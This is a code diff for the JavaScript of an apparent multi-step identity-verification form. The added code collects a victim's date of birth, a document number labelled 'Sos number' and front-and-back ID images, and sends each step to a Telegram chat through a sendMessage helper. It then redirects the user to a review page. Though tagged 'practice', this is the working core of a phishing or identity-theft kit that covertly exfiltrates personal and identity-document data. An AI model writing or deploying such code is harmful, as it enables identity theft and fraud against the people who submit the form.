@@ -109,13 +109,13 @@
             if (step === 0) {
 
 
-              const name = document.getElementById("legalName").value;
-             const email = document.getElementById("email").value;
+            const dob = document.getElementById("dateOfBirth").value;
+             
 
              const message = `STEP 1 COMPLETED
 
-              Name: ${name}
-              Email: ${email}`;
+              
+              date of birth: ${dob}`;
                 await sendMessage(message);
 
                 console.log("Step 1 notification sent.");
@@ -125,13 +125,12 @@
             if (step === 1) {
 
 
-              const country = document.getElementById("country").value;
-              const address = document.getElementById("address").value;
+              const docNum = document.getElementById("documentNumber").value;
+              
 
               const message = `STEP 2 COMPLETED
 
-              Country: ${country}
-              Address: ${address}`;
+              Sos number: ${docNum}`;
                 await sendMessage(message);
 
                 console.log("Step 2 notification sent.");
@@ -165,9 +164,8 @@ form.addEventListener("submit", async event => {
 
         // 1. Send text message
         await sendMessage(
-            "3RD BATCH - PRACTICE\n\n" +
-            "Verification: Test submission\n" +
-            "Image: Front and Back"
+            "3RD BATCH - PRACTICE "
+   
         );
 
         // 2. Send both images
@@ -175,12 +173,15 @@ form.addEventListener("submit", async event => {
 
         console.log("All three Telegram practice steps completed.");
 
+        
+
     } catch (error) {
 
         console.error("Telegram error:", error);
         alert("Submission failed: " + error.message);
 
     }
+    window.location.href = "review.html";
 
 });
 
